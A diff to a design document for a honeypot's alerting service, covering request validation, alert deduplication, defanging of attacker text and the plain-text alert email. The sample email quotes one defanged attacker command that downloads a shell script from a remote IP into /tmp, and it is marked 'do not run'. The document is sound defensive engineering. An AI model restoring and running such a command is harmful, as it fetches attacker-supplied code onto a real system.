@@ -387,12 +387,24 @@ The workflow's **decide** step (M2) invokes `hp-alerter` (M3) when
 
 `sample_commands` holds at most 5 entries, each truncated to 200 characters.
 
-`hp-alerter` (M3):
+`hp-alerter` (M3, [`services/alerter`](../services/alerter/README.md)):
+- **Rejects a bad request** (wrong `type` or `schema_version`, an invalid
+  `ip`, an `attacker_score` that isn't an integer from 0 to 100) by raising,
+  so it shows in the `hp-alerter-errors` alarm. A bad optional field is left
+  out of the email (`unknown`, `none`), never copied in.
 - **Deduplicates** with a conditional update on `hp-attackers.alerted_at`
-  (only if it's missing or older than 24 h).
-- **Defangs** attacker text: `http` becomes `hxxp`, and `.` in URLs and IPs
-  becomes `[.]`.
-- **Publishes plain text** to the SNS email topic.
+  (only if the attacker exists and `alerted_at` is missing or older than
+  24 h). It sets no other field, and not `version`. If the email then fails
+  to send, it puts `alerted_at` back, so Lambda's retry can send it.
+- **Cleans and defangs** attacker text: each sample on one line, without
+  control, zero-width or bidi characters, truncated at 200 characters. Then
+  `http` becomes `hxxp` (`https` → `hxxps`, `ftp` → `fxp`), and `.` in URL
+  hosts, IPv4 addresses and bare host names becomes `[.]`. File names
+  (`x.sh`, `a.tar.gz`) and paths keep their dots.
+- **Publishes plain text** to the SNS topic `hp-attack-alerts`
+  ([`hub/alerts`](../infra/live/hub/alerts/README.md)), which only
+  `hp-alerter` may publish to. Each member's email is subscribed in the
+  console.
 
 **Subject (fixed, never contains attacker text):**
 `[honeypot] High-risk attacker`
@@ -412,7 +424,14 @@ Sample commands (attacker-controlled, defanged, do not run):
   wget hxxp://198[.]51[.]100[.]7/x.sh -O /tmp/x.sh
 
 Blocklisted until 2026-12-08 08:18 UTC.
+
+One email per IP per 24 hours. Details: Grafana, Honeypot: sessions.
 ```
+
+The blocklist line comes from the attacker's `block_status` and
+`block_expires_at`. If the IP isn't blocked (its session wasn't verified), it
+reads `Not blocklisted: the session isn't verified.` With no sample commands,
+the sample block is `No sample commands.`
 
 ## 8. Blocklist (workflow → API)
 
@@ -545,7 +564,7 @@ Each item shows the proposal and the owner. Tick it, or change it, in this PR.
   - **Proposed:** the section 5 table as written, with IPs including an
     optional `:port`, and `<BLOB>` only for runs that look encoded (digits and
     mixed case, or `+`/`=`), so long plain words stay readable.
-- [ ] **Alert boundary:** the workflow invokes `hp-alerter` with structured
+- [x] **Alert boundary:** the workflow invokes `hp-alerter` with structured
   data, and M3 formats, deduplicates and sends. *(M2, M3)*
 - [ ] **`/stats` source:** computed from `by-day` GSI queries (with a projection
   of only the fields it needs) plus a 60 s cache. If Day-3 volume makes that
